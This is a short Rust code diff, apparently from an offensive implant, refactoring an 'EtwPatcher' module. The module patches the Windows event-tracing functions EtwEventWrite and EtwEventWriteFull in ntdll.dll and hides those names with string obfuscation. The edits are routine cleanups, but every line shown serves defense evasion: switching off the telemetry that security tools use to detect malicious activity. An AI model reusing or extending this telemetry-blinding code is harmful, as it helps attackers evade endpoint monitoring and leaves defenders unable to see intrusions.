@@ -86,7 +86,7 @@ impl EtwPatcher {
         info!("[ETW] Patching ETW telemetry functions...");
         
         // Patch EtwEventWrite
-        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWrite")) {
+        match self.patch_function(obfstr::obfstr!("ntdll.dll"), obfstr::obfstr!("EtwEventWrite")) {
             Ok(_) => {
                 self.etw_event_write_patched = true;
                 info!("[ETW]  EtwEventWrite patched");
@@ -97,7 +97,7 @@ impl EtwPatcher {
         }
 
         // Patch EtwEventWriteFull  
-        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWriteFull")) {
+        match self.patch_function(obfstr::obfstr!("ntdll.dll"), obfstr::obfstr!("EtwEventWriteFull")) {
             Ok(_) => {
                 self.etw_event_write_full_patched = true;
                 info!("[ETW]  EtwEventWriteFull patched");
@@ -234,7 +234,7 @@ pub fn patch_etw() -> Result<EtwPatchStatus, String> {
 
 /// Check if ETW is currently patched
 pub fn is_etw_patched() -> bool {
-    ETW_PATCHER.lock().map_or(false, |g| g.as_ref().map_or(false, |p| p.is_patched()))
+    ETW_PATCHER.lock().is_ok_and(|g| g.as_ref().is_some_and(|p| p.is_patched()))
 }
 
 /// Initialize ETW patching module
